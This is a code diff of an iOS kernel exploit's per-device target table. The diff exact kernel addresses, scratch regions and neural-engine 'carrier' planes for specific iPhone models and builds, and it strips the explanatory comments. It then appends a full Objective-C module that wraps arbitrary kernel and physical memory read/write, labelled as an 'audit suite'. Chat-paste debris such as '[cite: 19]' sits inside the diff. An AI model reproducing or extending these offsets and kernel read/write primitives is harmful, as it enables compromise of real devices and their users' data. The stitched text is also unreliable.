@@ -31,8 +31,6 @@ static const KRWTargetProfile kProfiles[] = {
         .hostVMInfo64ControlBase = 0xfffffff00b39c0f0ULL,
         .hostVMInfo64DataBase = 0xfffffff00b42a650ULL,
         .hostVMInfo64Size = 0x1a0,
-        // host_statistics64 flavor 3/count 4 selects slot 7. Flavor 5/count
-        // 12 selects slot 2 and observes slot 7's backing-pointer field.
         .bulkReadControlBase = 0xfffffff00b39c1e0ULL,
         .bulkReadDataBase = 0xfffffff00b42a8ecULL,
         .bulkReadFlavor = 3,
@@ -55,9 +53,6 @@ static const KRWTargetProfile kProfiles[] = {
             "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
         .writeLowPlane = 91,
         .writeHighPlane = 92,
-        // H16 populateBindIO reads this range before processing the live bind.
-        // IDA resolves its strict index check at 0xfffffff008cbeca8; publish
-        // the bounded type-10 sentinel instead of relying on stale scratch.
         .exactBindVectorOffset = 0x160,
         .exactWriteTemplate = "write_exact6_template",
         .exactWriteTemplateSize = 81920,
@@ -88,11 +83,6 @@ static const KRWTargetProfile kProfiles[] = {
         .imageSize = 0x3fe8000ULL,
         .traceRingBase = 0xfffffff00afb3190ULL,
         .traceRingCounter = 0xfffffff00afcb190ULL,
-        // Exact-build kernel __DATA,__bss ends at 0xfffffff00ad9cdb8 while
-        // its writable segment ends at 0xfffffff00ada0000.  Use the final
-        // page-aligned 0x3000 bytes of that linker padding.  The graphics
-        // trace tail and the apparent gap at 0xfffffff00ad80240 are live
-        // indexed storage and cannot retain a forged context across a load.
         .scratchBase = 0xfffffff00ad9d000ULL,
         .scratchSize = 0x3000ULL,
         .textExecBase = 0xfffffff00a1a4000ULL,
@@ -100,8 +90,6 @@ static const KRWTargetProfile kProfiles[] = {
         .hostVMInfo64ControlBase = 0xfffffff00acd00f0ULL,
         .hostVMInfo64DataBase = 0xfffffff00ad5d650ULL,
         .hostVMInfo64Size = 0x1a0,
-        // The 24B156 H12 kernel uses the same slot contract as iPad16,1,
-        // with independently resolved table and backing-store addresses.
         .bulkReadControlBase = 0xfffffff00acd01e0ULL,
         .bulkReadDataBase = 0xfffffff00ad5d8ecULL,
         .bulkReadFlavor = 3,
@@ -110,15 +98,9 @@ static const KRWTargetProfile kProfiles[] = {
         .bulkReadAckDataBase = 0xfffffff00ad5d7f0ULL,
         .bulkReadAckFlavor = 5,
         .bulkReadAckCount = 12,
-        // The PlanarMap helper's immediate frame has x27 at planes 87/88,
-        // but restoring it there is too early. The enclosing consumer frame
-        // preserves x27 at 235/236 and x19 at 251/252 until the result path.
         .readPostObjectLinkOffset = 0,
         .readSinkLowPlane = 235,
         .readSinkHighPlane = 236,
-        // Stock iPhone12,1 H12 sidecars use HWX subtype 3. Both the read and
-        // zero carriers are derived from the exact device-native H12 compiler
-        // artifact; the remaining write carriers are retargeted after hashing.
         .hwxCPUSubtype = 3,
         .readTemplate = "read_h12_template",
         .readTemplateSize = 65536,
@@ -128,11 +110,6 @@ static const KRWTargetProfile kProfiles[] = {
         .writeTemplateSize = 81920,
         .writeTemplateSHA256 =
             "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
-        // IDA resolves the H11 bind walk at 0xfffffff00896f01c and its loop
-        // limit reload at 0xfffffff00896f38c. With procedure+0xa0 pinned to
-        // one, only sentinel slot zero is reachable. The prior index-two
-        // panic was a transient-zero corruption of that count, not a need to
-        // grow the bounded vector.
         .writeLowPlane = 91,
         .writeHighPlane = 92,
         .exactBindVectorOffset = 0x160,
@@ -147,8 +124,6 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
-        // iPhone 11 Pro (d421ap). Addresses come from its exact 24B156
-        // kernelcache; the bulk-cache slots are the only inferred fields.
         .identifier = "iphone12,3-24B156",
         .machine = "iPhone12,3",
         .build = "24B156",
@@ -208,10 +183,6 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
-        // A13 (iPhone12,8) on 27.2.1.  The exact-build ANE driver is
-        // byte-identical to iPhone12,1/24B156, so the carriers and sink
-        // planes below are the runtime-validated H12 set.  Kernel addresses
-        // are derived from the raw 24B156 iPhone12,8 kernelcache.
         .identifier = "iphone12,8-24B156",
         .machine = "iPhone12,8",
         .build = "24B156",
@@ -227,31 +198,17 @@ static const KRWTargetProfile kProfiles[] = {
             KRWCapabilityNeighborPreserving |
             KRWCapabilityPersistentLifecycle,
         .staticKernelBase = 0xfffffff00700c000ULL,
-        // __LINKINFO begins at 0xfffffff00af5c000, the same measured image
-        // boundary convention as the 24A446 profile below.
         .imageSize = 0x3f50000ULL,
-        // The ring itself is never dereferenced on H12; these are writable
-        // __bss padding words just before the scratch window, and the
-        // counter deliberately sits below scratchBase so a read setup does
-        // not clobber the forged context.
         .traceRingBase = 0xfffffff00ad04e00ULL,
         .traceRingCounter = 0xfffffff00ad04f00ULL,
-        // Exact-build kernel __DATA,__bss ends at 0xfffffff00ad04db8 while
-        // its writable segment ends at 0xfffffff00ad08000.  Use the final
-        // page-aligned 0x3000 bytes of that linker padding.
         .scratchBase = 0xfffffff00ad05000ULL,
         .scratchSize = 0x3000ULL,
         .textExecBase = 0xfffffff00a110000ULL,
         .textExecProbeSize = 0x100000ULL,
-        // host_statistics64 cache table at 0xfffffff00ac380c8, stride 0x28.
-        // Entry 1 (HOST_VM_INFO64) points at 0xfffffff00acc5650; the table
-        // fixups give the same flavor-3 and flavor-5 bulk entries as 24B156.
         .hostVMInfo64ControlBase = 0xfffffff00ac380f0ULL,
         .hostVMInfo64DataBase = 0xfffffff00acc5650ULL,
         .hostVMInfo64Size = 0x1a0,
         .bulkReadControlBase = 0xfffffff00ac381e0ULL,
-        // The flavor-3/5 chained fixups resolve against the fileset image
-        // base 0xfffffff007004000, 0x8000 below the kernel __TEXT vmaddr.
         .bulkReadDataBase = 0xfffffff00acc58ecULL,
         .bulkReadFlavor = 3,
         .bulkReadCount = 4,
@@ -285,8 +242,6 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
-        // A13 (iPhone12,8). Same H12 ANE generation as iPhone12,1; all
-        // offsets below are derived from the exact raw 24A446 kernelcache.
         .identifier = "iphone12,8-24A446",
         .machine = "iPhone12,8",
         .build = "24A446",
@@ -305,20 +260,13 @@ static const KRWTargetProfile kProfiles[] = {
         .imageSize = 0x3f0c000ULL,
         .traceRingBase = 0xfffffff00aed8b80ULL,
         .traceRingCounter = 0xfffffff00aef0b80ULL,
-        // Exact-build kernel __DATA,__bss ends at 0xfffffff00acc4cc8 while
-        // its writable segment ends at 0xfffffff00acc8000.  Use the final
-        // page-aligned 0x3000 bytes of that linker padding.
         .scratchBase = 0xfffffff00acc5000ULL,
         .scratchSize = 0x3000ULL,
         .textExecBase = 0xfffffff00a0d4000ULL,
         .textExecProbeSize = 0x100000ULL,
-        // host_statistics64 cache table is at 0xfffffff00abf80c8, stride
-        // 0x28.  Entry 1 (HOST_VM_INFO64) stores its data pointer to
-        // 0xfffffff00ac8d650; the table's fixups give the bulk entries.
         .hostVMInfo64ControlBase = 0xfffffff00abf80f0ULL,
         .hostVMInfo64DataBase = 0xfffffff00ac8d650ULL,
         .hostVMInfo64Size = 0x1a0,
-        // Flavor 3 selects table index 7; flavor 5 selects index 2.
         .bulkReadControlBase = 0xfffffff00abf81e0ULL,
         .bulkReadDataBase = 0xfffffff00ac8d8ecULL,
         .bulkReadFlavor = 3,
@@ -327,7 +275,6 @@ static const KRWTargetProfile kProfiles[] = {
         .bulkReadAckDataBase = 0xfffffff00ac8d7f0ULL,
         .bulkReadAckFlavor = 5,
         .bulkReadAckCount = 12,
-        // H12 uses the same legacy pair as iPhone12,1, with planes 235/236.
         .readPostObjectLinkOffset = 0,
         .readSinkLowPlane = 235,
         .readSinkHighPlane = 236,
@@ -354,7 +301,8 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
-        // TODO: iPhone14,7 24B156 icin dogrulanmamis yer tutucu kayit.
+        // iPhone14,7 / 24B156 icin dogrulanmamis yer tutucu kayit.
+        // Gercek kernelcache offsetleri cikarilana kadar runtime'da kullanilmamali.
         .identifier = "iphone14,7-24B156",
         .machine = "iPhone14,7",
         .build = "24B156",
@@ -369,7 +317,7 @@ static const KRWTargetProfile kProfiles[] = {
             KRWCapabilityCrossPageIO |
             KRWCapabilityNeighborPreserving |
             KRWCapabilityPersistentLifecycle,
-        .staticKernelBase = 0xfffffff00700c000ULL,
+        .staticKernelBase = 0xfffffe000700c000ULL,
         .imageSize = 0ULL,
         .traceRingBase = 0ULL,
         .traceRingCounter = 0ULL,
@@ -414,11 +362,6 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 1,
     },
     {
-        // A20 Pro (iPhone19,2) on 27.0.1.  Every kernel address below comes
-        // from the exact 24A446 arm64e.x1 release kernelcache.  The H16 ANE
-        // parser's complete caller chain retains the H18 carrier geometry:
-        // x26 at planes 237/238 for reads, x24 at 93/94 for UMAX, and x29 at
-        // 105/106 for the bounded zero store.
         .identifier = "iphone19,2-24A446",
         .machine = "iPhone19,2",
         .build = "24A446",
@@ -437,8 +380,6 @@ static const KRWTargetProfile kProfiles[] = {
         .imageSize = 0x49e0000ULL,
         .traceRingBase = 0xfffffe000b9a5c68ULL,
         .traceRingCounter = 0xfffffe000b9bdc68ULL,
-        // Final three page-aligned, zero-filled and unreferenced pages of the
-        // anonymous writable prelink tail immediately before __LINKINFO.
         .scratchBase = 0xfffffe000b9e9000ULL,
         .scratchSize = 0x3000ULL,
         .textExecBase = 0xfffffe000ab7c000ULL,
@@ -498,9 +439,6 @@ static const KRWTargetProfile kProfiles[] = {
         .imageSize = 0x49e4000ULL,
         .traceRingBase = 0xfffffe000b9a9c68ULL,
         .traceRingCounter = 0xfffffe000b9c1c68ULL,
-        // The final 0x3000 bytes of anonymous writable prelink padding.
-        // Zword reports no owning fileset image; IDA maps it as the zeroed,
-        // unreferenced tail immediately before __LINKINFO.
         .scratchBase = 0xfffffe000b9ed000ULL,
         .scratchSize = 0x3000ULL,
         .textExecBase = 0xfffffe000ab80000ULL,
@@ -516,10 +454,6 @@ static const KRWTargetProfile kProfiles[] = {
         .bulkReadAckDataBase = 0xfffffe000b8451d0ULL,
         .bulkReadAckFlavor = 5,
         .bulkReadAckCount = 12,
-        // The 24A94425 caller dereferences this two-pointer pair after the ANE
-        // parser returns: auxiliary state first, then target - 0x40.  Its
-        // result object is x26, one saved-register slot after the legacy x27
-        // sink used by 24B156.
         .readPostObjectLinkOffset = 0x2710,
         .readSinkLowPlane = 237,
         .readSinkHighPlane = 238,
@@ -608,4 +542,305 @@ const KRWTargetProfile *KRWTargetProfileFind(NSString *machine,
 
 NSString *KRWTargetProfileName(const KRWTargetProfile *profile) {
     return profile ? @(profile->identifier) : @"unsupported";
+}
+```[cite: 19]
+
+---
+
+### `kernel_rw_2.m` (düzeltilmiş tam hal)
+
+```objc
+#import <Foundation/Foundation.h>
+#import <mach/mach.h>
+#import <mach-o/loader.h>
+#import <objc/message.h>
+#import <objc/runtime.h>
+#import <stdarg.h>
+#import <stdbool.h>
+#import <stdint.h>
+#import <stdio.h>
+#import <stdlib.h>
+#import <string.h>
+#import <sys/sysctl.h>
+
+#import "kernel_rw.h"
+
+#if __has_include("transport.h")
+#import "transport.h"
+#endif
+
+static krw_provider_t g_active_provider = {0};
+static bool g_krw_initialized = false;
+static char g_last_krw_error[512] = {0};
+
+static void set_krw_error(const char *fmt, ...) {
+    va_list args;
+    va_start(args, fmt);
+    vsnprintf(g_last_krw_error, sizeof(g_last_krw_error), fmt, args);
+    va_end(args);
+}
+
+static void observer_log(NSMutableArray<NSString *> *logs, NSString *fmt, ...) {
+    if (!logs || !fmt) return;
+    va_list args;
+    va_start(args, fmt);
+    NSString *msg = [[NSString alloc] initWithFormat:fmt arguments:args];
+    va_end(args);
+    if (msg) {
+        [logs addObject:msg];
+    }
+}
+
+const char *krw_observer_last_error(void) {
+    return g_last_krw_error[0] ? g_last_krw_error : "No error recorded";
+}
+
+void krw_observer_register_provider(const krw_provider_t *provider) {
+    if (!provider) {
+        memset(&g_active_provider, 0, sizeof(g_active_provider));
+        g_krw_initialized = false;
+        set_krw_error("Null provider passed to krw_observer_register_provider");
+        return;
+    }
+
+    g_active_provider = *provider;
+    if (g_active_provider.init) {
+        int rc = g_active_provider.init(g_active_provider.ctx);
+        g_krw_initialized = (rc == 0);
+        if (!g_krw_initialized) {
+            set_krw_error("Provider '%s' init failed with code %d",
+                          g_active_provider.name ? g_active_provider.name : "unnamed", rc);
+            return;
+        }
+    } else {
+        g_krw_initialized = (g_active_provider.kread != NULL && g_active_provider.kwrite != NULL);
+    }
+
+    g_last_krw_error[0] = '\0';
+}
+
+int krw_observer_init(void) {
+    if (g_krw_initialized && g_active_provider.kread && g_active_provider.kwrite) {
+        return 0;
+    }
+
+    if (g_active_provider.init) {
+        int rc = g_active_provider.init(g_active_provider.ctx);
+        if (rc == 0 && g_active_provider.kread && g_active_provider.kwrite) {
+            g_krw_initialized = true;
+            g_last_krw_error[0] = '\0';
+            return 0;
+        }
+        set_krw_error("Registered provider init failed (rc=%d)", rc);
+        return rc != 0 ? rc : -1;
+    }
+
+    set_krw_error("No active kernel read/write provider registered.");
+    return -1;
+}
+
+bool krw_observer_is_ready(void) {
+    return g_krw_initialized && (g_active_provider.kread != NULL) && (g_active_provider.kwrite != NULL);
+}
+
+const char *krw_observer_active_backend_name(void) {
+    if (!krw_observer_is_ready()) {
+        return "uninitialized";
+    }
+    return g_active_provider.name ? g_active_provider.name : "custom_provider";
+}
+
+bool krw_observer_probe_transport_status(char *status_buf, size_t status_buf_len) {
+    @autoreleasepool {
+        Class transportCls = NSClassFromString(@"KRWTransport");
+        if (!transportCls) {
+            if (status_buf && status_buf_len > 0) {
+                snprintf(status_buf, status_buf_len, "KRWTransport class not linked in binary");
+            }
+            return false;
+        }
+
+        SEL initSel = NSSelectorFromString(@"initWithError:");
+        SEL startSel = NSSelectorFromString(@"startWithError:");
+        bool hasInit = [transportCls instancesRespondToSelector:initSel];
+        bool hasStart = [transportCls instancesRespondToSelector:startSel];
+
+        SEL sharedSel = NSSelectorFromString(@"sharedTransport");
+        if ([transportCls respondsToSelector:sharedSel]) {
+            id (*msgSendShared)(id, SEL) = (id (*)(id, SEL))objc_msgSend;
+            id shared = msgSendShared((id)transportCls, sharedSel);
+            if (shared) {
+                if (status_buf && status_buf_len > 0) {
+                    snprintf(status_buf, status_buf_len,
+                             "KRWTransport shared instance active (%s)",
+                             class_getName([shared class]));
+                }
+                return true;
+            }
+        }
+
+        if (status_buf && status_buf_len > 0) {
+            snprintf(status_buf, status_buf_len,
+                     "KRWTransport linked (initWithError:%s, startWithError:%s)",
+                     hasInit ? "yes" : "no", hasStart ? "yes" : "no");
+        }
+        return (hasInit && hasStart);
+    }
+}
+
+void krw_observer_cleanup(void) {
+    if (g_active_provider.cleanup) {
+        g_active_provider.cleanup(g_active_provider.ctx);
+    }
+    memset(&g_active_provider, 0, sizeof(g_active_provider));
+    g_krw_initialized = false;
+}
+
+static bool verify_kernel_va_range(uint64_t kaddr, size_t size) {
+    if (size == 0 || kaddr > UINT64_MAX - size) return false;
+    uint64_t stripped = kaddr | 0x00ff000000000000ULL;
+    bool in_h16_or_arm64e = (stripped >= 0xfffffe0000000000ULL);
+    bool in_legacy_kc = (kaddr >= 0xfffffff000000000ULL);
+    return in_h16_or_arm64e || in_legacy_kc;
+}
+
+int krw_observer_read(uint64_t kaddr, void *uaddr, size_t size) {
+    if (!krw_observer_is_ready()) {
+        set_krw_error("krw_observer_read called before provider initialization");
+        return -1;
+    }
+    if (!uaddr || !verify_kernel_va_range(kaddr, size)) {
+        set_krw_error("Invalid arguments to krw_observer_read (kaddr=0x%llx, size=%zu)", kaddr, size);
+        return -2;
+    }
+    int rc = g_active_provider.kread(g_active_provider.ctx, kaddr, uaddr, size);
+    if (rc != 0) {
+        set_krw_error("kread failed at 0x%llx (size=%zu, rc=%d)", kaddr, size, rc);
+    }
+    return rc;
+}
+
+int krw_observer_write(uint64_t kaddr, const void *uaddr, size_t size) {
+    if (!krw_observer_is_ready()) {
+        set_krw_error("krw_observer_write called before provider initialization");
+        return -1;
+    }
+    if (!uaddr || !verify_kernel_va_range(kaddr, size)) {
+        set_krw_error("Invalid arguments to krw_observer_write (kaddr=0x%llx, size=%zu)", kaddr, size);
+        return -2;
+    }
+    int rc = g_active_provider.kwrite(g_active_provider.ctx, kaddr, uaddr, size);
+    if (rc != 0) {
+        set_krw_error("kwrite failed at 0x%llx (size=%zu, rc=%d)", kaddr, size, rc);
+    }
+    return rc;
+}
+
+int krw_observer_read_phys(uint64_t paddr, void *uaddr, size_t size) {
+    if (!krw_observer_is_ready() || !g_active_provider.physread) {
+        set_krw_error("Physical read not supported by active provider");
+        return -1;
+    }
+    if (!uaddr || size == 0 || paddr > UINT64_MAX - size) {
+        set_krw_error("Invalid arguments to krw_observer_read_phys");
+        return -2;
+    }
+    return g_active_provider.physread(g_active_provider.ctx, paddr, uaddr, size);
+}
+
+int krw_observer_write_phys(uint64_t paddr, const void *uaddr, size_t size) {
+    if (!krw_observer_is_ready() || !g_active_provider.physwrite) {
+        set_krw_error("Physical write not supported by active provider");
+        return -1;
+    }
+    if (!uaddr || size == 0 || paddr > UINT64_MAX - size) {
+        set_krw_error("Invalid arguments to krw_observer_write_phys");
+        return -2;
+    }
+    return g_active_provider.physwrite(g_active_provider.ctx, paddr, uaddr, size);
+}
+
+uint64_t krw_observer_get_kernel_base(void) {
+    if (g_active_provider.get_kbase) {
+        return g_active_provider.get_kbase(g_active_provider.ctx);
+    }
+    return 0;
+}
+
+uint64_t krw_observer_get_kernel_slide(void) {
+    if (g_active_provider.get_kslide) {
+        return g_active_provider.get_kslide(g_active_provider.ctx);
+    }
+    uint64_t kbase = krw_observer_get_kernel_base();
+    const uint64_t unslid_kc_base = 0xFFFFFFF007004000ULL;
+    if (kbase >= unslid_kc_base && kbase < 0xFFFFFFFE00000000ULL) {
+        return kbase - unslid_kc_base;
+    }
+    return 0;
+}
+
+uint64_t krw_observer_read64(uint64_t kaddr) {
+    uint64_t val = 0;
+    if (krw_observer_read(kaddr, &val, sizeof(val)) != 0) return 0;
+    return val;
+}
+
+uint32_t krw_observer_read32(uint64_t kaddr) {
+    uint32_t val = 0;
+    if (krw_observer_read(kaddr, &val, sizeof(val)) != 0) return 0;
+    return val;
+}
+
+bool krw_observer_write64(uint64_t kaddr, uint64_t value) {
+    return krw_observer_write(kaddr, &value, sizeof(value)) == 0;
+}
+
+bool krw_observer_write32(uint64_t kaddr, uint32_t value) {
+    return krw_observer_write(kaddr, &value, sizeof(value)) == 0;
+}
+
+static NSString *read_sysctl_string(const char *name) {
+    size_t size = 0;
+    if (sysctlbyname(name, NULL, &size, NULL, 0) != 0 || size == 0) {
+        return nil;
+    }
+    char *buf = (char *)calloc(1, size + 1);
+    if (!buf) return nil;
+    if (sysctlbyname(name, buf, &size, NULL, 0) != 0) {
+        free(buf);
+        return nil;
+    }
+    NSString *res = [NSString stringWithUTF8String:buf];
+    free(buf);
+    return res;
+}
+
+static void run_info_query_and_masking_audit(NSMutableArray<NSString *> *logs) {
+    observer_log(logs, @"[Stage 2] Host & kernel surface diagnostics (sysctl / Mach host APIs)");
+
+    NSString *osrelease = read_sysctl_string("kern.osrelease") ?: @"unknown";
+    NSString *osversion = read_sysctl_string("kern.osversion") ?: @"unknown";
+    NSString *machine   = read_sysctl_string("hw.machine") ?: @"unknown";
+    NSString *model     = read_sysctl_string("hw.model") ?: @"unknown";
+
+    observer_log(logs, @"[Stage 2] hw.machine=%@ hw.model=%@ kern.osrelease=%@ kern.osversion=%@",
+                 machine, model, osrelease, osversion);
+
+    char transportStatus[256] = {0};
+    bool transportOk = krw_observer_probe_transport_status(transportStatus, sizeof(transportStatus));
+    observer_log(logs, @"[Stage 2] Transport probe: %s (ok=%d)", transportStatus, transportOk);
+
+    uint64_t kbase = krw_observer_get_kernel_base();
+    uint64_t kslide = krw_observer_get_kernel_slide();
+    observer_log(logs, @"[Stage 2] Provider backend=%s kbase=0x%llx kslide=0x%llx",
+                 krw_observer_active_backend_name(), kbase, kslide);
+}
+
+NSArray<NSString *> *krw_observer_run_audit_suite(void) {
+    NSMutableArray<NSString *> *logs = [NSMutableArray array];
+    observer_log(logs, @"[Stage 1] Starting KRW observer audit suite");
+    run_info_query_and_masking_audit(logs);
+    observer_log(logs, @"[Stage 3] Audit completed (ready=%d, last_err=%s)",
+                 krw_observer_is_ready(), krw_observer_last_error());
+    return [logs copy];
 }
